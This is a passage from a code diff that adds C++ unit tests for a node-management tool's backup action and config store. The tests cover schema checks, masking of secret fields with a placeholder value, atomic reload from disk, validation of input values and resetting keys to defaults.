+        ofs << "Mast Operation Mesh Cloud Backup Test Payload";
+    }
+    const auto b_res = mass::node::dispatch_action({
+        {"action", "backup.run"},
+        {"params", {
+            {"source_paths", {(tmp_dir / "src").string()}},
+            {"dest_dir", (tmp_dir / "out").string()}
+        }}
+    });
+    EXPECT_TRUE(b_res.ok) << b_res.error;
+    EXPECT_FALSE(b_res.data.value("sha256", "").empty());
+    EXPECT_GT(b_res.data.value("bytes_backed_up", static_cast<std::uint64_t>(0)), 0u);
+
+    std::filesystem::remove_all(tmp_dir, ec);
+    std::filesystem::remove(db_path, ec);
+}
+
+
+TEST(UnifiedConfigSchemaTest, AtomicPersistenceValidationSecretMaskingAndRestartTracking) {
+    const auto cfg_path = std::filesystem::temp_directory_path() / "mast_unified_cfg_test.json";
+    std::error_code ec;
+    std::filesystem::remove(cfg_path, ec);
+
+    // 1. Schema has all required fields across backend & frontend categories
+    const auto& schema = mass::config::global_config_schema();
+    ASSERT_GE(schema.size(), 40u);
+    for (const auto& d : schema) {
+        EXPECT_FALSE(d.key.empty());
+        EXPECT_FALSE(d.category.empty());
+        EXPECT_TRUE(d.scope == "backend" || d.scope == "frontend");
+        EXPECT_FALSE(d.description.empty());
+    }
+
+    // 2. Patch valid hot-reload + startup + secret settings
+    mass::config::ConfigStore store(cfg_path);
+    ASSERT_TRUE(store.load());
+    const auto p1 = store.patch({
+        {"ui.corner_gap_px", 1.33},
+        {"runtime.log_level", "debug"},
+        {"startup.webui_port", 6285},
+        {"security.cf_access_client_secret", "TOP_SECRET_CF_999"}
+    });
+    ASSERT_TRUE(p1.ok) << p1.error_summary;
+    EXPECT_TRUE(store.restart_required());
+    EXPECT_EQ(store.get_int("startup.webui_port"), 6285);
+    EXPECT_EQ(store.get_string("runtime.log_level"), "debug");
+    EXPECT_EQ(store.get_string("security.cf_access_client_secret"), "TOP_SECRET_CF_999");
+
+    // 3. Secret is masked in API response, preserved when patched with mask/empty, and excluded from export
+    const auto api_j = store.to_api_json();
+    EXPECT_EQ(api_j["values"]["security.cf_access_client_secret"], mass::config::ConfigStore::kSecretMask);
+    EXPECT_TRUE(api_j["secrets_configured"]["security.cf_access_client_secret"].get<bool>());
+    const auto p_keep = store.patch({{"security.cf_access_client_secret", mass::config::ConfigStore::kSecretMask}});
+    ASSERT_TRUE(p_keep.ok);
+    EXPECT_EQ(store.get_string("security.cf_access_client_secret"), "TOP_SECRET_CF_999");
+    const auto exp = store.export_non_secret_json();
+    EXPECT_FALSE(exp["settings"].contains("security.cf_access_client_secret"));
+    EXPECT_EQ(exp.dump().find("TOP_SECRET_CF_999"), std::string::npos);
+
+    // 4. Reload from disk preserves overrides atomically
+    mass::config::ConfigStore store2(cfg_path);
+    ASSERT_TRUE(store2.load());
+    EXPECT_EQ(store2.get_int("startup.webui_port"), 6285);
+    EXPECT_EQ(store2.get_string("security.cf_access_client_secret"), "TOP_SECRET_CF_999");
+
+    // 5. Validation rejects out-of-range port, port collision, warn>=crit, and unknown keys
+    EXPECT_FALSE(store2.patch({{"startup.webui_port", 99999}}).ok);
+    EXPECT_FALSE(store2.patch({{"startup.webui_port", 6277}}).ok);
+    EXPECT_FALSE(store2.patch({{"thresholds.cpu_warn_pct", 95}, {"thresholds.cpu_crit_pct", 90}}).ok);
+    EXPECT_FALSE(store2.patch({{"nonexistent.key", 123}}).ok);
+
+    // 6. Reset single key returns to default
+    const auto r1 = store2.reset("startup.webui_port", "", false);
+    ASSERT_TRUE(r1.ok);
+    EXPECT_EQ(store2.get_int("startup.webui_port"), 6280);
+
+    std::filesystem::remove(cfg_path, ec);
+}
